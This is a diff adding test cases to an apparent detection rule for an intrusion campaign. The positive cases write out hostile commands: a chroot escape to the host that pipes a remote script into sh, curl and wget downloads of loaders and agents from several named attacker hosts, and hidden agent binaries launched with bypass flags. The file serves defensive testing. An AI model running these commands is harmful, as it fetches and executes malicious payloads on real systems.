@@ -25,6 +25,46 @@ cases:
     event:
       Image: /dev/shm/.cache_ab12
       CommandLine: /dev/shm/.cache_ab12 --nosb
+  - name: untagged /dl/ fetch piped to sh from the 123872 domain (November 26th Docker container command)
+    expect: true
+    event:
+      Image: /bin/sh
+      CommandLine: /bin/sh -c chroot /host /bin/sh -c 'curl -fsSL -m60 https://123872.xyz/Q1fc8a9OCb7AsC6f/dl/dbee0f0c-61d0-429d-97fc-93fb1c2b8970|sh'
+  - name: December 5th /assets/ command with the ivanti project tag
+    expect: true
+    event:
+      Image: /bin/sh
+      CommandLine: sh -c "curl -fsL -m180 https://cloudfare.agency/Q1fc8a9OCb7AsC6f/assets/88a5eff4-d1f1-4a16-8bb2-1c78a17f12d0 | TD_PROJ=ivanti sh"
+  - name: path token fetch from an unlisted host
+    expect: true
+    event:
+      Image: /usr/bin/wget
+      CommandLine: wget -qO- https://198.51.100.9/Q1fc8a9OCb7AsC6f/dl/a16d3d74-31e8-43a9-8256-62016f221415
+  - name: loader fetched from the operator server address
+    expect: true
+    event:
+      Image: /bin/sh
+      CommandLine: sh -c curl -fsL -m60 http://130.94.37.220/stg.sh | sh
+  - name: agent mirror download from the public R2 bucket
+    expect: true
+    event:
+      Image: /usr/bin/curl
+      CommandLine: curl -fsL -m180 https://pub-9f713b44098e49fc88246a955a24dd58.r2.dev/agent-linux-arm64 -o /tmp/.cache_1234
+  - name: NemesIIS loader host
+    expect: true
+    event:
+      Image: /usr/bin/curl
+      CommandLine: curl -s http://149.104.111.71/x
+  - name: hidden .td-agent started from /var/tmp with --bypass
+    expect: true
+    event:
+      Image: /var/tmp/.td-agent
+      CommandLine: /var/tmp/.td-agent --bypass
+  - name: hidden .td-agent started from a home directory with --nosb
+    expect: true
+    event:
+      Image: /home/web/.td-agent
+      CommandLine: /home/web/.td-agent --nosb
   - name: /tmp/.ia without the agent flags
     expect: false
     event:
@@ -45,3 +85,23 @@ cases:
     event:
       Image: /usr/bin/make
       CommandLine: make TD_PROJ=web build
+  - name: hidden .td-agent without the agent flags
+    expect: false
+    event:
+      Image: /var/tmp/.td-agent
+      CommandLine: /var/tmp/.td-agent --help
+  - name: download from a different R2 bucket
+    expect: false
+    event:
+      Image: /usr/bin/curl
+      CommandLine: curl -fsL https://pub-0123456789abcdef0123456789abcdef.r2.dev/release.tar.gz -o release.tar.gz
+  - name: correctly spelled cloudflare.agency lookup
+    expect: false
+    event:
+      Image: /usr/bin/curl
+      CommandLine: curl -s https://cloudflare.agency/
+  - name: dl path on an unrelated site
+    expect: false
+    event:
+      Image: /usr/bin/curl
+      CommandLine: curl -fsSL https://example.com/dl/installer.sh -o installer.sh
